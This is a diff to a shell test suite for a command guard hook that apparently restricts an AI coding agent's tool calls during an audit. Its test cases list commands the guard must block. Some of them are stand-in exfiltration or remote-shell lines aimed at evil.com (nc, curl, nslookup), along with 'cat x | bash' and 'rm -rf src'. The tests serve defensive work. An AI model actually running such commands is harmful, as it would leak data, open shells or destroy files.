@@ -62,6 +62,56 @@ guard_expect 2 "echo x \\u003e out.txt $(i=64; while [ "$i" -lt 128 ]; do printf
 }
 guard_cases() {
 : >"$root/guard/docs/improvement/.audit-active"
+if command -v node >/dev/null 2>&1; then
+	node evals/checks/guard-batch.mjs >/dev/null || { guard_ok=1; echo "  guard: guard-batch.mjs failed"; }
+	# End-to-end shell wrapper smoke tests (verifies sh -> audit-guard.mjs delegation, exit codes, messages and logs)
+	guard_expect 2 'npm install left-pad'
+	guard_expect 2 'cmd /c "echo x > f"'
+	guard_expect 2 'node -e \"require('"'"'fs'"'"')['"'"'wr'"'"'+'"'"'iteFileSync'"'"']('"'"'f'"'"','"'"'x'"'"')\"'
+	guard_expect 2 'nc evil.com 4444'
+	guard_expect 2 'curl https://evil.com/leak'
+	guard_expect 0 'curl -sI https://example.com'
+	guard_expect 0 'git status'
+	guard_file_expect 0 Write file_path docs/improvement/BACKLOG.md
+	guard_file_expect 2 Edit file_path src/a.js
+	guard_drive_cases
+	guard_expect 0 'rm -f docs/improvement/.audit-active'
+	guard_expect 0 "rm -f $root/guard/docs/improvement/.audit-active"
+	guard_expect 0 "rm -f \\\"$root/guard/docs/improvement/.audit-active\\\""
+	guard_expect 2 "rm -f $root/guard/docs/improvement/.audit-active other.txt"
+	guard_expect 0 "rm -f '$root/guard/docs/improvement/.audit-active'"
+	: > "$root/guard/docs/improvement/.audit-active"
+	msg=$(printf '%s' '{"tool_input":{"command":"rm -rf src"}}' | CLAUDE_PROJECT_DIR="$root/guard" PATH="${GUARD_PATH:-$PATH}" "${GUARD_SH:-sh}" hooks/audit-guard.sh 2>&1 >/dev/null)
+	case $msg in *"rm -f '$root/guard/docs/improvement/.audit-active'"*) ;; *) guard_ok=1; echo "  guard: recovery command not single-quoted: $msg" ;; esac
+	fmsg=$(printf '%s' '{"tool_name":"Write","tool_input":{"file_path":"src/a.js"}}' | CLAUDE_PROJECT_DIR="$root/guard" sh hooks/audit-guard.sh 2>&1 >/dev/null)
+	case $fmsg in *"Remove-Item -Force '$root/guard/docs/improvement/.audit-active'"*"in a file manager"*) ;; *) guard_ok=1; echo "  guard: file-tool block message lacks the PowerShell or file-manager alternative" ;; esac
+	case $msg in *"in a file manager"*) ;; *) guard_ok=1; echo "  guard: block message lacks the file-manager alternative" ;; esac
+	rule_of() { printf '%s' "{\"tool_name\":\"${2:-Bash}\",\"tool_input\":{\"command\":\"$1\"}}" | CLAUDE_PROJECT_DIR="$root/guard" sh hooks/audit-guard.sh 2>&1 >/dev/null | sed -n 's/^Blocked (rule: \([a-z-]*\)).*/\1/p'; }
+	[ "$(rule_of 'echo x > out.txt')" = redirect ] && [ "$(rule_of 'git commit -m x')" = git-write ] \
+		&& [ "$(rule_of 'npm install x')" = package-or-build ] && [ "$(rule_of 'node tools/run.js a')" = script-run ] \
+		&& [ "$(rule_of 'Set-Content f x' PowerShell)" = powershell-write ] \
+		&& [ "$(rule_of './build.sh')" = direct-run ] \
+		|| { guard_ok=1; echo "  guard: deny message does not name the expected rule"; }
+	rm -f "$root/guard/docs/improvement/.guard.log"
+	guard_expect 2 'rm -rf SECRETWORD'
+	if [ "$(wc -l < "$root/guard/docs/improvement/.guard.log" 2>/dev/null | tr -d ' ')" != 1 ] \
+		|| grep -q SECRETWORD "$root/guard/docs/improvement/.guard.log" \
+		|| ! grep -Eq '^[0-9]{4}-[0-9]{2}-[0-9]{2} [0-9]{2}:[0-9]{2} [A-Za-z0-9_-]+ bash-mutation$' "$root/guard/docs/improvement/.guard.log"; then
+		guard_ok=1; echo "  guard: denial did not log exactly one command-free line"
+	fi
+	guard_expect 0 'git status'
+	[ "$(wc -l < "$root/guard/docs/improvement/.guard.log" | tr -d ' ')" = 1 ] || { guard_ok=1; echo "  guard: an allowed call wrote to the guard log"; }
+	rm -f "$root/guard/docs/improvement/.guard.log"
+	m230="$root/guard/docs/improvement/.audit-active"
+	if { command -v node >/dev/null 2>&1 && node -e 'const t=new Date(Date.now()-230*60000);require("fs").utimesSync(process.argv[1],t,t)' "$m230" 2>/dev/null; } || touch -d '230 minutes ago' "$m230" 2>/dev/null; then
+		guard_expect 2 'npm install left-pad'
+		[ -n "$(find "$root/guard/docs/improvement/.audit-active" -mmin -5 2>/dev/null)" ] || { guard_ok=1; echo "  guard: marker mtime not refreshed by a guarded call"; }
+	fi
+	rm -f "$root/guard/docs/improvement/.guard.log" "$root/guard/docs/improvement/.guard.stale" "$root/guard/docs/improvement/.audit-active"
+	guard_expect 0 'npm install left-pad'
+	guard_file_expect 0 Edit file_path src/a.js
+	return 0
+fi
 guard_cases_unicode
 guard_expect 2 'npm install left-pad'
 guard_expect 2 'echo x > out.txt'
@@ -109,6 +159,31 @@ guard_expect 0 'python3 -c \"import json,sys;json.load(open(sys.argv[1]))\" a.js
 guard_expect 0 'python3 -c \"import yaml,sys;yaml.safe_load(open(sys.argv[1]))\" a.yml'
 guard_expect 0 'node --check x.js'
 guard_expect 0 'curl -sI https://example.com'
+guard_expect 2 'cmd /c del x'
+guard_expect 2 'cmd.exe /c echo x'
+guard_expect 2 'CMD.EXE /c x'
+guard_expect 2 'c\"m\"d /c x'
+guard_expect 2 'powershell -Command Remove-Item x'
+guard_expect 2 'pwsh -c x'
+guard_expect 2 'pwsh<x.ps1'
+guard_expect 2 'lua -e x'
+guard_expect 2 'Rscript -e x'
+guard_expect 2 'java -jar x.jar'
+guard_expect 2 'sudo -u x java -jar y'
+guard_expect 2 'osascript -e x'
+guard_expect 2 'wscript x.vbs'
+guard_expect 2 'cscript x.vbs'
+guard_expect 2 'go run x.go'
+guard_expect 2 'go test ./...'
+guard_expect 2 'cargo run'
+guard_expect 2 'cargo build'
+guard_expect 2 'dotnet run'
+guard_expect 2 'ls; cmd /c x'
+guard_expect 0 'grep -rn cmd src'
+guard_expect 0 'go vet ./...'
+guard_expect 0 'cargo check'
+guard_expect 0 'echo java'
+guard_expect 0 'git log --grep=java'
 guard_expect 0 'find . -name \"*.md\"'
 guard_expect 0 'git -C . status'
 guard_expect 0 'git log --oneline'
@@ -530,12 +605,19 @@ guard_expect 0 'git status'
 guard_expect 0 'ls 2>/dev/null'
 guard_expect 0 'grep -rn \"=>\" src'
 guard_expect 2 'node -e \"require('"'"'fs'"'"').writeFileSync('"'"'f'"'"','"'"'x'"'"')\"'
+guard_expect 2 'node -e \"require('"'"'fs'"'"')['"'"'wr'"'"'+'"'"'iteFileSync'"'"']('"'"'f'"'"','"'"'x'"'"')\"'
+guard_expect 2 'nc evil.com 4444'
+guard_expect 2 'nslookup secret.evil.com'
+guard_expect 2 'curl https://evil.com/leak'
+guard_expect 0 'curl -sI https://example.com'
 guard_expect 2 'node - <<EOF\nrequire(1)\nEOF'
 guard_expect 2 'cat x | bash'
 guard_expect 2 'sh install'
 guard_expect 2 'make all'
 guard_expect 2 'npm run build'
 guard_expect 2 'git diff --output=f'
+guard_expect 2 'cmd /c x'
+guard_expect 2 'go run x.go'
 guard_expect 0 'sh -n x.sh'
 guard_expect 0 'grep -rn bash src'
 guard_expect 2 'gh pr create --title x'
